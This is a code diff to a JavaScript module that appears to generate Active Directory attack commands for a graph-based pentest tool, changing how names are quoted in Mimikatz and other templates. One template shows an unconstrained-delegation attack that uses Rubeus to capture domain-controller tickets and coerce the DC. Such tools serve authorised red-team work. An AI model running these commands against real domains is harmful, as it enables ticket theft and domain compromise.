@@ -46,7 +46,7 @@ export function commandSafe(name) {
 
 // A name such as "ws1 --log=x" must stay one word, or it adds options to the tool. markName tags the
 // characters that split or expand a word outside quotes; quoteNames quotes the tagged words that a
-// template left unquoted and removes the tags.
+// template left unquoted and removes the tags. Mimikatz splits its lines at double quotes only.
 const SPACE_TAG = "\ue000";
 const CHAR_TAG = "\ue001";
 
@@ -58,8 +58,9 @@ function quoteNames(text) {
   const plain = (s) => s.replaceAll(SPACE_TAG, " ").replaceAll(CHAR_TAG, "");
   return text.split("\n").map((line) => {
     if (line.startsWith("#")) return plain(line);
+    const q = /^[a-z]+::/.test(line) ? '"' : "'";
     return line.replace(/'[^']*'|"[^"]*"|[^\s'"]+/g, (word) =>
-      /^['"]/.test(word) || !/[\ue000\ue001]/.test(word) ? plain(word) : `'${plain(word)}'`);
+      /^['"]/.test(word) || !/[\ue000\ue001]/.test(word) ? plain(word) : `${q}${plain(word)}${q}`);
   }).join("\n");
 }
 
@@ -838,8 +839,8 @@ export const EDGE_INTEL = {
         `# Cleanup: remove the DNS record\n${dns("remove")}\n` +
         `# Cleanup: remove the SPN\n${spn(`${own} --remove`)}`;
     },
-    windowsAbuse: ({ srcSam, srcName, srcKind, dom, dc }) => {
-      const host = srcKind === "Computer" ? stripDomain(srcName) : `<host_running_${srcSam}>`;
+    windowsAbuse: ({ srcName, srcKind, dom, dc }) => {
+      const host = srcKind === "Computer" ? stripDomain(srcName) : "<unconstrained_host>";
       return `# Capture incoming TGTs, as an administrator on the unconstrained host\n` +
         `Rubeus.exe monitor /interval:5 /nowrap /targetuser:<dc_name$>\n` +
         `# Coerce the DC toward it, from any machine\n` +
@@ -1885,7 +1886,8 @@ export function getEdgeIntel({
   let srcSam = rawSam;
   let idNote = "";
   if (srcKind === "Group") {
-    srcSam = `<a member of ${rawSam}>`;
+    // Tagged spaces, so that the quotes a word needs go round the whole placeholder.
+    srcSam = `<a member of ${rawSam}>`.replaceAll(" ", SPACE_TAG);
     idNote = `# ${stripDomain(srcName)} is a group. Run these as any account you control that is a member of it, and put that account where you see <a member of ${stripDomain(srcName)}>.\n`;
   } else if (srcKind === "Computer") {
     // markName first, like a user source, so a name with a space stays one quoted word.
